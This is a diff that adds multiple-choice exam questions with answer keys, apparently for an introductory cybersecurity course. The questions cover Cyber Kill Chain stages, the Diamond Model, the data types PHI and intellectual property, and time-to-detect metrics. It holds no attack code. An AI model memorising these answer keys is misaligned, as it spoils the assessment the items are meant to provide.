+right = ["Command and control"]
+wrong = ["Weaponization", "Delivery", "Reconnaissance"]
+why = "The malware is already installed. This is the attacker keeping in touch."
+
+[[exams.questions]]
+q = "Which step in the Kill Chain can you almost never see?"
+right = ["Weaponization"]
+wrong = ["Delivery", "Installation", "Command and control"]
+why = "The attacker makes the file on their own computer, before anything reaches you."
+
+[[exams.questions]]
+q = "Match each fact to its corner of the Diamond Model."
+targets = [
+    { name = "Adversary", items = ["A known criminal group"] },
+    { name = "Capability", items = ["The malware that they used"] },
+    { name = "Infrastructure", items = ["The server that they sent it from"] },
+    { name = "Victim", items = ["The payroll clerk's laptop"] },
+]
+why = "If you know one corner, use it to look for the others."
+
+[[exams.questions]]
+q = "Which one is PHI?"
+right = ["A blood test result with the patient's name"]
+wrong = ["A company's source code", "A list of server addresses", "A film star's birthday"]
+why = "It's health information that can be tied to a person. Source code is intellectual property, and a birthday is PII."
+
+[[exams.questions]]
+q = "Which one is intellectual property?"
+right = ["The design of a product that isn't on sale yet"]
+wrong = ["An employee's home address and phone number", "A patient's X-ray and the doctor's notes", "A customer's card number"]
+why = "It's something that the company created and owns."
+
+[[exams.questions]]
+q = "Malware arrived on Monday, and was noticed on Thursday. What do those three days measure?"
+right = ["Time to detect"]
+wrong = ["Time to contain", "Time to respond", "Time to recover"]
+why = "It runs from the start of the attack until you notice it."
+
+[[exams.questions]]
+q = "Why does a slow time to detect make scope analysis harder?"
+right = ["The attacker has had longer to reach other systems"]
+wrong = ["The logs are written in another format", "The CVSS score goes up each day", "The malware's hash gets longer"]
+why = "More systems, accounts and data could be affected, so there's more to check."
